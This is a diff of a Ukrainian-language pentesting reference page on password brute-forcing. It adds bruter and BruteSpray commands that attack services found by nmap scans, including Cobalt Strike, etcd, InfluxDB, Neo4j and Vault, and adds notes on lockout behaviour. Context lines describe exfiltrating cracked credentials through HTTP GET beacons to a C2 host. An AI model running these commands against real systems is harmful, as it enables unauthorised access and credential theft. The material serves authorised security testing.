@@ -105,6 +105,19 @@ Finished in 0.920s.
 - **Викрадайте дані успішних підключень** за допомогою невеликих HTTP GET-маяків, наприклад `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (коди служб, як-от `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), використовуючи той самий User-Agent поширеного браузера, щоб не привертати уваги.
 - **Перебирання облікових даних phpMyAdmin** може охоплювати близько 80 імовірних шляхів за допомогою `GET /index.php?lang=en`, виявляти маркери PMA (тема `pmahomme`/`phpmyadmin.css`/`navigation.php`) і аналізувати `codemirror.css?v=X.Y.Z`, щоб вибрати спосіб автентифікації: версії `<4.9` приймають параметри GET `pma_username`/`pma_password`; у версіях `>=4.9` використовується POST із `server=1`, CSRF-токеном `token` і тими самими обліковими даними.
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>Перебір паролів за файлами сканування
+
+Щоб перевірити кожну службу, виявлену під час сканування портів, замість запуску окремого інструмента для кожної служби, [BruteSpray](https://github.com/x90skysn3k/brutespray) і [bruter](https://github.com/vflame6/bruter) зчитують дані Nmap (GNMAP/XML), Nessus, і Nexpose та вибирають модуль для кожної виявленої служби.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>Служби
 
 Упорядковано за назвою служби в алфавітному порядку.
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [bruter](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Командний сервер Cobalt Strike
+
+Оператори підключаються до командного сервера за допомогою одного спільного пароля, тож вгадувати імена користувачів не потрібно: підбирають лише паролі.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+Щодо доступу без автентифікації та API 2.x на основі токенів див. [Тестування на проникнення InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md).
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+За замовчуванням Neo4j блокує обліковий запис на 5 секунд після 3 невдалих спроб входу, а заблокований обліковий запис не приймає навіть правильний пароль, тому під час підбору без обмеження частоти можна не знайти правильний пароль.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### Vault (HashiCorp)
+
+Блокування користувачів у Vault увімкнено за замовчуванням для методів автентифікації `userpass`, `ldap` і `approle`: 5 невдалих спроб входу блокують користувача на 15 хвилин, і заблокований користувач не зможе ввійти, доки блокування не закінчиться.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -777,8 +830,8 @@ hash-identifier
 
 - **Rockyou**
 - [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
-- [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
-- [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+- [**Каонаші**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
+- [**Seclists — паролі**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
 ### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**Інструменти для створення словників**
 
@@ -1039,5 +1092,10 @@ hashcat --example-hashes | grep -B1 -A2 "NTLM"
 - [14] [Що нового в hate_crack після версії 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [Політика hate_crack щодо призначення LLM](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Використання bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [Посібник bkcrack з атаки за відомим відкритим текстом](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [Посібник із відновлення пароля bkcrack за відомим відкритим текстом](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [Репозиторій BruteSpray і посібник із використання](https://github.com/x90skysn3k/brutespray)
+- [19] [Репозиторій bruter і посібник із використання](https://github.com/vflame6/bruter)
+- [20] [Посібник користувача Cobalt Strike: запуск Team Server](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Налаштування Neo4j: `dbms.security.auth_max_failed_attempts` і `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Блокування користувача Vault](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
